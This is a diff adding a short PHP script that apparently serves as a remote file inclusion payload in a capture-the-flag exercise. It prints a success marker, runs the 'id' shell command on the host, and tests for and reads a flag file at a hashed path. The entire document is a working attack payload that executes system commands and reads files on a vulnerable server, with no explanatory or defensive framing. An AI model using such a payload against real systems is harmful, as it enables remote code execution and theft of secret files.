@@ -1,0 +1,10 @@
+<?php
+echo "RFI_OK\n";
+echo "UID: " . trim(shell_exec("id")) . "\n";
+
+$f = '/flag/bbbbbf7beab6cef50e861fdbbe4cc2d4/flag.txt';
+
+var_dump(file_exists($f));
+var_dump(is_readable($f));
+var_dump(@file_get_contents($f));
+?>
